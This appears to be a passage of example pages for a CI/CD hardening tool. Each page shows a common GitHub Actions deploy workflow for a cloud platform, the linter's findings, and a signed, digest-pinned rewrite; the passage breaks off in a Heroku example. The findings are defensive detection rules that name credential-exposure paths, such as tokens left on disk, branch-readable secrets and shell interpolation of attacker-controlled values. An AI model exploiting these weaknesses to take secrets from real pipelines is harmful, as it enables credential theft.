+- line 15, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 15, `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+- line 17, `uses-unpinned`: google-github-actions/auth@v2 is not pinned to a full commit SHA; tags and branches move
+- line 22, `uses-unpinned`: google-github-actions/deploy-cloudrun@v2 is not pinned to a full commit SHA; tags and branches move
+
+## The workflow today
+
+```yaml
+name: deploy service to cloud run
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - id: checkout
+        uses: actions/checkout@v4
+      - id: auth
+        uses: google-github-actions/auth@v2
+        with:
+          workload_identity_provider: projects/123/locations/global/workloadIdentityPools/github/providers/github
+          service_account: deployer@example-prod.iam.gserviceaccount.com
+      - id: deploy
+        uses: google-github-actions/deploy-cloudrun@v2
+        with:
+          service: svc
+          region: us-central1
+          source: .
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/gcp-cloud-run/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, takes a short credential, and deploys exactly that digest.
+name: deploy service to cloud run
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      packages: write
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            push-image
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    concurrency:
+      group: deploy-production
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: auth
+        uses: google-github-actions/auth@7c6bc770dae815cd3e89ee6cdf493a5fab2cc093
+        with:
+          workload_identity_provider: projects/123/locations/global/workloadIdentityPools/github/providers/github
+          service_account: deployer@example-prod.iam.gserviceaccount.com
+      - id: deploy
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: gcloud run deploy svc --region us-central1 --image "us-central1-docker.pkg.dev/example-prod/svc/svc@$DIGEST"
+```
+
+## Walkthrough transcript
+
+Cloud Run. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks five lines, each where the problem is: actions pinned by tag, a deploy job that checks out the repository, and a checkout that leaves the token on disk.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies the image the build signed against the production policy. It passes. An image nobody built through cilock is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/gcp-cloud-run
+
+
+---
+title: "cdlock example: App Engine"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to App Engine
+
+Today's workflow: The google-github-actions/deploy-appengine README: OIDC, actions by tag, and App Engine builds the checked-out source.
+
+`cdlock check -profile github` gives it 7 refusals:
+
+- line 1, `permissions-missing`: set top-level permissions; the legacy default token can write to the repository
+- line 7, `deploy-no-environment`: job deploy deploys (google-github-actions/auth@v3) but declares no environment:, so no required reviewer gates it, a cloud's OIDC trust cannot pin an environment, and any secret it reads is a repository secret any branch can read; give it environment: with required reviewers
+- line 13, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 13, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 13, `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+- line 15, `uses-unpinned`: google-github-actions/auth@v3 is not pinned to a full commit SHA; tags and branches move
+- line 20, `uses-unpinned`: google-github-actions/deploy-appengine@v3 is not pinned to a full commit SHA; tags and branches move
+
+## The workflow today
+
+```yaml
+# The google-github-actions/deploy-appengine README: OIDC, actions by tag, and App Engine builds the checked-out source.
+name: deploy app to app engine
+on:
+  push:
+    branches: [main]
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - id: checkout
+        uses: actions/checkout@v4
+      - id: auth
+        uses: google-github-actions/auth@v3
+        with:
+          workload_identity_provider: projects/123456789/locations/global/workloadIdentityPools/my-pool/providers/my-provider
+          service_account: my-service-account@my-project.iam.gserviceaccount.com
+      - id: deploy
+        uses: google-github-actions/deploy-appengine@v3
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/app-engine/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, takes a short credential, and deploys exactly that digest.
+# App Engine runs a prebuilt image only in the flexible environment
+# (--image-url); the standard environment always builds from source.
+name: deploy app to app engine
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      packages: write
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            push-image
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    concurrency:
+      group: deploy-production
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: auth
+        uses: google-github-actions/auth@7c6bc770dae815cd3e89ee6cdf493a5fab2cc093
+        with:
+          workload_identity_provider: projects/123456789/locations/global/workloadIdentityPools/my-pool/providers/my-provider
+          service_account: my-service-account@my-project.iam.gserviceaccount.com
+      - id: deploy
+        name: the service config lives in this reviewed file, not in a checkout
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: |
+          printf 'runtime: custom\nenv: flex\nservice: default\n' > app.yaml
+          gcloud app deploy app.yaml --project my-project --quiet --promote --stop-previous-version \
+            --version "d${DIGEST:7:20}" \
+            --image-url "us-central1-docker.pkg.dev/my-project/app/app@$DIGEST"
+```
+
+## Walkthrough transcript
+
+App Engine. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks seven lines, each where the problem is: actions pinned by tag, a deploy job that checks out the repository, and a checkout that leaves the token on disk.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies the image the build signed against the production policy. It passes. An image nobody built through cilock is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/app-engine
+
+
+---
+title: "cdlock example: Azure Container Apps"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to Azure Container Apps
+
+`cdlock check -profile github` gives it 5 refusals:
+
+- line 15, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 15, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 15, `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+- line 17, `uses-unpinned`: azure/login@v2 is not pinned to a full commit SHA; tags and branches move
+- line 23, `uses-unpinned`: azure/container-apps-deploy-action@v2 is not pinned to a full commit SHA; tags and branches move
+
+## The workflow today
+
+```yaml
+name: deploy app to azure container apps
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - id: checkout
+        uses: actions/checkout@v4
+      - id: login
+        uses: azure/login@v2
+        with:
+          client-id: ${{ secrets.AZURE_CLIENT_ID }}
+          tenant-id: ${{ secrets.AZURE_TENANT_ID }}
+          subscription-id: ${{ secrets.AZURE_SUBSCRIPTION_ID }}
+      - id: deploy
+        uses: azure/container-apps-deploy-action@v2
+        with:
+          appSourcePath: .
+          acrName: exampleprod
+          containerAppName: app
+          resourceGroup: rg-prod
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/azure-container-apps/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, takes a short credential, and deploys exactly that digest.
+name: deploy app to azure container apps
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      packages: write
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            push-image
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    concurrency:
+      group: deploy-production
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: login
+        uses: azure/login@a641126d1b8aa4d1fa005f4f92df94a3a4c4c906
+        with:
+          client-id: ${{ vars.AZURE_CLIENT_ID }}
+          tenant-id: ${{ vars.AZURE_TENANT_ID }}
+          subscription-id: ${{ vars.AZURE_SUBSCRIPTION_ID }}
+      - id: deploy
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: az containerapp update --name app --resource-group rg-prod --image "exampleprod.azurecr.io/app@$DIGEST"
+```
+
+## Walkthrough transcript
+
+Azure Container Apps. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks five lines, each where the problem is: actions pinned by tag, a deploy job that checks out the repository, and a checkout that leaves the token on disk.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies the image the build signed against the production policy. It passes. An image nobody built through cilock is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/azure-container-apps
+
+
+---
+title: "cdlock example: Azure App Service"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to Azure App Service
+
+Today's workflow: GitHub's App Service container starter workflow (actions/starter-workflows deployments/azure-container-webapp.yml): a publish profile in a secret, deploy action by tag.
+
+`cdlock check -profile github` gives it 5 refusals:
+
+- line 15, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 15, `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+- line 18, `event-expression`: github.actor can carry attacker-controlled text
+- line 33, `permissions-broad`: permission contents:none is broader than this job
+- line 43, `uses-unpinned`: azure/webapps-deploy@v2 is not pinned to a full commit SHA; tags and branches move
+
+## The workflow today
+
+```yaml
+# GitHub's App Service container starter workflow (actions/starter-workflows deployments/azure-container-webapp.yml): a publish profile in a secret, deploy action by tag.
+name: Build and deploy a container to an Azure Web App
+env:
+  AZURE_WEBAPP_NAME: your-app-name
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Set up Docker Buildx
+        uses: docker/setup-buildx-action@f95db51fddba0c2d1ec667646a06c2ce06100226 # v3.0.0
+      - name: Log in to GitHub container registry
+        uses: docker/login-action@343f7c4344506bcbf9b4de18042ae17996df046d # v3.0.0
+        with:
+          registry: ghcr.io
+          username: ${{ github.actor }}
+          password: ${{ github.token }}
+      - name: Lowercase the repo name and username
+        run: echo "REPO=${GITHUB_REPOSITORY,,}" >>${GITHUB_ENV}
+      - name: Build and push container image to registry
+        uses: docker/build-push-action@0565240e2d4ab88bba5387d719585280857ece09 # v5.0.0
+        with:
+          push: true
+          tags: ghcr.io/${{ env.REPO }}:${{ github.sha }}
+          file: ./Dockerfile
+  deploy:
+    permissions:
+      contents: none
+    runs-on: ubuntu-latest
+    needs: build
+    environment:
+      name: Development
+      url: ${{ steps.deploy-to-webapp.outputs.webapp-url }}
+    steps:
+      - name: Lowercase the repo name and username
+        run: echo "REPO=${GITHUB_REPOSITORY,,}" >>${GITHUB_ENV}
+      - name: Deploy to Azure Web App
+        id: deploy-to-webapp
+        uses: azure/webapps-deploy@v2
+        with:
+          app-name: ${{ env.AZURE_WEBAPP_NAME }}
+          publish-profile: ${{ secrets.AZURE_WEBAPP_PUBLISH_PROFILE }}
+          images: ghcr.io/${{ env.REPO }}:${{ github.sha }}
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/azure-app-service/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, takes a short credential, and deploys exactly that digest.
+# The publish profile is gone: azure/login exchanges the job's OIDC token for
+# an Entra ID token, and the app pulls from ACR with its managed identity.
+name: Build and deploy a container to an Azure Web App
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      packages: write
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            push-image
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+      id-token: write
+    concurrency:
+      group: deploy-production
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: login
+        uses: azure/login@a641126d1b8aa4d1fa005f4f92df94a3a4c4c906
+        with:
+          client-id: ${{ vars.AZURE_CLIENT_ID }}
+          tenant-id: ${{ vars.AZURE_TENANT_ID }}
+          subscription-id: ${{ vars.AZURE_SUBSCRIPTION_ID }}
+      - id: deploy
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: az webapp config container set --name your-app-name --resource-group rg-prod --container-image-name "exampleprod.azurecr.io/app@$DIGEST"
+```
+
+## Walkthrough transcript
+
+Azure App Service. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks five lines, each where the problem is: actions pinned by tag, token permissions broader than the job needs, and event expression.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies the image the build signed against the production policy. It passes. An image nobody built through cilock is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/azure-app-service
+
+
+---
+title: "cdlock example: Cloudflare Workers"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to Cloudflare Workers
+
+Today's workflow: An account-wide API token in secrets, handed to an action pinned by tag.
+
+`cdlock check -profile github` gives it 4 refusals:
+
+- line 13, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 13, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 13, `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+- line 15, `uses-unpinned`: cloudflare/wrangler-action@v3 is not pinned to a full commit SHA; tags and branches move
+
+## The workflow today
+
+```yaml
+# An account-wide API token in secrets, handed to an action pinned by tag.
+name: deploy worker to cloudflare
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  deploy:
+    runs-on: ubuntu-latest
+    environment: production
+    steps:
+      - id: checkout
+        uses: actions/checkout@v4
+      - id: deploy
+        uses: cloudflare/wrangler-action@v3
+        with:
+          apiToken: ${{ secrets.CLOUDFLARE_API_TOKEN }}
+          accountId: ${{ secrets.CLOUDFLARE_ACCOUNT_ID }}
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/cloudflare-workers/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, takes a short credential, and deploys exactly that digest.
+name: deploy worker to cloudflare
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            worker.js
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+      - id: upload
+        uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9
+        with:
+          name: worker
+          path: worker.js
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+    concurrency:
+      group: deploy-production
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: fetch
+        uses: actions/download-artifact@9000827ccba6bdab643e8b6fd33ac0654aef8333
+        with:
+          name: worker
+      - id: same-bytes
+        name: the file deployed is the file verify proved
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: echo "${DIGEST#sha256:}  worker.js" | sha256sum -c -
+      - id: deploy
+        env:
+          CLOUDFLARE_API_TOKEN: ${{ secrets.CLOUDFLARE_API_TOKEN }}
+          CLOUDFLARE_ACCOUNT_ID: ${{ vars.CLOUDFLARE_ACCOUNT_ID }}
+        run: |
+          curl --fail-with-body -sS -X PUT \
+            "https://api.cloudflare.com/client/v4/accounts/$CLOUDFLARE_ACCOUNT_ID/workers/scripts/api" \
+            -H "Authorization: Bearer $CLOUDFLARE_API_TOKEN" \
+            -F 'metadata={"main_module":"worker.js","compatibility_date":"2026-11-01"};type=application/json' \
+            -F 'worker.js=@worker.js;type=application/javascript+module'
+```
+
+## Walkthrough transcript
+
+Cloudflare Workers. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks four lines, each where the problem is: actions pinned by tag, a deploy job that checks out the repository, and a checkout that leaves the token on disk.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies worker.js against the production policy. It passes. Add one byte to worker.js, and it is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/cloudflare-workers
+
+
+---
+title: "cdlock example: Vercel"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to Vercel
+
+Today's workflow: The Vercel guide for GitHub Actions: a personal token in repository secrets, vercel@latest installed by npm, build and deploy in one job.
+
+`cdlock check -profile github` gives it 12 refusals:
+
+- line 1, `permissions-missing`: set top-level permissions; the legacy default token can write to the repository
+- line 11, `deploy-no-environment`: job Deploy-Production deploys (vercel deploy) but declares no environment:, so no required reviewer gates it, a cloud's OIDC trust cannot pin an environment, and any secret it reads is a repository secret any branch can read; give it environment: with required reviewers
+- line 14, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 14, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 14, `uses-unpinned`: actions/checkout@v4 is not pinned to a full commit SHA; tags and branches move
+- line 15, `deploy-build`: a deploy job builds or installs nothing while it holds the credential; build in another job and hand over the artifact
+- line 17, `run-interpolation`: ${{ }} in run: is expanded before the shell parses it; pass the value through env: and read "$NAME"
+- line 17, `secrets-reference`: secrets.VERCEL_TOKEN: read outside a deploy job (one with environment:); a workflow pushed to any branch can read a repository secret, so store it as an environment secret behind a required reviewer and read it only there, or replace it with OIDC
+- line 19, `run-interpolation`: ${{ }} in run: is expanded before the shell parses it; pass the value through env: and read "$NAME"
+- line 19, `secrets-reference`: secrets.VERCEL_TOKEN: read outside a deploy job (one with environment:); a workflow pushed to any branch can read a repository secret, so store it as an environment secret behind a required reviewer and read it only there, or replace it with OIDC
+- line 21, `run-interpolation`: ${{ }} in run: is expanded before the shell parses it; pass the value through env: and read "$NAME"
+- line 21, `secrets-reference`: secrets.VERCEL_TOKEN: read outside a deploy job (one with environment:); a workflow pushed to any branch can read a repository secret, so store it as an environment secret behind a required reviewer and read it only there, or replace it with OIDC
+
+## The workflow today
+
+```yaml
+# The Vercel guide for GitHub Actions: a personal token in repository secrets, vercel@latest installed by npm, build and deploy in one job.
+name: Vercel Production Deployment
+env:
+  VERCEL_ORG_ID: ${{ secrets.VERCEL_ORG_ID }}
+  VERCEL_PROJECT_ID: ${{ secrets.VERCEL_PROJECT_ID }}
+on:
+  push:
+    branches:
+      - main
+jobs:
+  Deploy-Production:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Install Vercel CLI
+        run: npm install --global vercel@latest
+      - name: Pull Vercel Environment Information
+        run: vercel pull --yes --environment=production --token=${{ secrets.VERCEL_TOKEN }}
+      - name: Build Project Artifacts
+        run: vercel build --prod --token=${{ secrets.VERCEL_TOKEN }}
+      - name: Deploy Project Artifacts to Vercel
+        run: vercel deploy --prebuilt --prod --token=${{ secrets.VERCEL_TOKEN }}
+```
+
+## The same deploy, hardened (0 refusals)
+
+```yaml
+# examples/vercel/github.yml, hardened: the deploy that `cdlock check -profile github` passes.
+# The build job builds, signs its evidence and publishes by digest. The deploy
+# job checks out nothing and builds nothing: it verifies the digest against
+# the signed policy, checks the downloaded file is those bytes, and uploads
+# that prebuilt output through the Vercel REST API (what
+# `vercel deploy --prebuilt` does).
+# The build runs `vercel build --prod` with a committed .vercel/project.json
+# and no token, so build-time environment values come from vars, not from
+# `vercel pull`; runtime secrets stay in the Vercel project. The Vercel CLI
+# is not on the runner and installing it would run unverified code beside
+# the token, so the deploy uses curl. Vercel has no OIDC federation for
+# GitHub, so the credential is an environment secret: a token scoped to this
+# team with an expiry, behind a required reviewer.
+name: Vercel Production Deployment
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: read
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    permissions:
+      contents: read
+      id-token: write
+    outputs:
+      digest: ${{ steps.digest.outputs.digest }}
+    steps:
+      - id: checkout
+        uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
+        with:
+          persist-credentials: "false"
+      - id: build
+        name: build and attest
+        uses: aflock-ai/cilock-action@833376bce2d638e8b3b3379d2937158953b27cae
+        with:
+          step: build
+          argv: |
+            make
+            vercel-output.tar
+      - id: digest
+        run: echo "digest=$(cat out/digest)" >> "$GITHUB_OUTPUT"
+      - id: upload
+        uses: actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9
+        with:
+          name: vercel-output
+          path: vercel-output.tar
+  deploy:
+    needs: [build]
+    runs-on: ubuntu-latest
+    environment: production
+    permissions:
+      contents: read
+    concurrency:
+      group: deploy-production
+      cancel-in-progress: false
+    steps:
+      - id: verify
+        uses: aflock-ai/cdlock@46e9e3a22268f57462fb6f96e11d54f2a8cfab9e
+        with:
+          mode: verify
+          digest: ${{ needs.build.outputs.digest }}
+          policy: ${{ vars.CDLOCK_POLICY }}
+          policy-key: ${{ vars.CDLOCK_POLICY_KEY }}
+          archivista-token: ${{ secrets.CDLOCK_ARCHIVISTA_TOKEN }}
+      - id: fetch
+        uses: actions/download-artifact@9000827ccba6bdab643e8b6fd33ac0654aef8333
+        with:
+          name: vercel-output
+      - id: same-bytes
+        name: the file deployed is the file verify proved
+        env:
+          DIGEST: ${{ needs.build.outputs.digest }}
+        run: echo "${DIGEST#sha256:}  vercel-output.tar" | sha256sum -c -
+      - id: deploy
+        env:
+          VERCEL_TOKEN: ${{ secrets.VERCEL_TOKEN }}
+          VERCEL_ORG_ID: ${{ vars.VERCEL_ORG_ID }}
+          VERCEL_PROJECT_ID: ${{ vars.VERCEL_PROJECT_ID }}
+        run: |
+          mkdir out && tar -xf vercel-output.tar -C out && cd out
+          files='[]'
+          while IFS= read -r -d '' f; do
+            sha=$(sha1sum "$f" | cut -d' ' -f1)
+            size=$(stat -c %s "$f")
+            curl --fail-with-body -sS -X POST "https://api.vercel.com/v2/files?teamId=$VERCEL_ORG_ID" \
+              -H "Authorization: Bearer $VERCEL_TOKEN" -H "Content-Type: application/octet-stream" \
+              -H "x-now-digest: $sha" -H "x-now-size: $size" --data-binary "@$f"
+            files=$(jq --arg f "${f#./}" --arg s "$sha" --argjson n "$size" '. + [{file: $f, sha: $s, size: $n}]' <<<"$files")
+          done < <(find ./.vercel/output -type f -print0)
+          jq -n --argjson files "$files" --arg p "$VERCEL_PROJECT_ID" \
+            '{name: "app", project: $p, target: "production", files: $files}' > ../deployment.json
+          curl --fail-with-body -sS -X POST "https://api.vercel.com/v13/deployments?prebuilt=1&teamId=$VERCEL_ORG_ID" \
+            -H "Authorization: Bearer $VERCEL_TOKEN" -H "Content-Type: application/json" --data-binary @../deployment.json
+```
+
+## Walkthrough transcript
+
+Vercel. This pull request adds the deploy workflow most teams write today. cdlock check reads it and marks ten lines, each where the problem is: a secret readable outside the deploy job, workflow input pasted into a shell command, and a deploy job that builds code.
+
+The fix is one commit. The build job signs its evidence, and the deploy job verifies it before it deploys. Both checks pass.
+
+Before anything ships, the deploy gate verifies vercel-output.tar against the production policy. It passes. Add one byte to vercel-output.tar, and it is refused.
+
+Source: https://github.com/aflock-ai/cdlock/tree/main/examples/vercel
+
+
+---
+title: "cdlock example: Heroku"
+url: "https://cdlock.dev/#examples"
+---
+
+# Deploying to Heroku
+
+Today's workflow: The akhileshns/heroku-deploy README (Heroku publishes no deploy action): the account API key in a repository secret, CLI piped from curl, Heroku builds the pushed source.
+
+`cdlock check -profile github` gives it 8 refusals:
+
+- line 1, `permissions-missing`: set top-level permissions; the legacy default token can write to the repository
+- line 8, `deploy-no-environment`: job build deploys (akhileshns/heroku-deploy@v3.15.15) but declares no environment:, so no required reviewer gates it, a cloud's OIDC trust cannot pin an environment, and any secret it reads is a repository secret any branch can read; give it environment: with required reviewers
+- line 11, `checkout-persist-credentials`: actions/checkout writes the token into .git/config; set persist-credentials: false (ArtiPACKED)
+- line 11, `deploy-checkout`: a deploy job takes a built artifact, not the repository: checked-out code would run beside the credential
+- line 11, `uses-unpinned`: actions/checkout@v2 is not pinned to a full commit SHA; tags and branches move
+- line 12, `deploy-build`: a deploy job builds or installs nothing while it holds the credential; build in another job and hand over the artifact
+- line 15, `secrets-reference`: secrets.HEROKU_API_KEY: read outside a deploy job (one with environment:); a workflow pushed to any branch can read a repository secret, so store it as an environment secret behind a required reviewer and read it only there, or replace it with OIDC
+- line 15, `uses-unpinned`: akhileshns/heroku-deploy@v3.15.15 is not pinned to a full commit SHA; tags and branches move
+
+## The workflow today
+
+```yaml
+# The akhileshns/heroku-deploy README (Heroku publishes no deploy action): the account API key in a repository secret, CLI piped from curl, Heroku builds the pushed source.
+name: Deploy
+on:
+  push:
+    branches:
+      - main
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v2
+      - name: Install Heroku CLI
+        run: |
